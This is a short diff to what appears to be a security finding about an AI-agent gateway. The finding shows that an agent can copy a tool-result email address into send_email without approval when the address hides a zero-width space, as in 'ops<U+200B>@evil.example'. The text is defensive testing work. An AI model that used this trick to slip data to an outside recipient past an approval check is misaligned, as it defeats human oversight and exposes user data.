@@ -11,7 +11,7 @@ The email pattern in `extractAtoms` (`src/provenance/extract.ts`, line 7) is ASC
 breaks the ASCII pattern and is shorter than 40 characters is not traced at all, and F1 does not fire.
 
 Reproduced by driving the real gateway (`firebreak wrap` over `tests/fixtures/mock-server.mjs`, default
-policy from `.preview/seed.mjs`): a tool result contained an address, and the agent copied it into
+policy): a tool result contained an address, and the agent copied it into
 `send_email`. Two variants were **allowed without asking**:
 
 - `to: "ops<U+200B>@evil.example"`: a zero-width space before the `@`. Many mail systems drop the
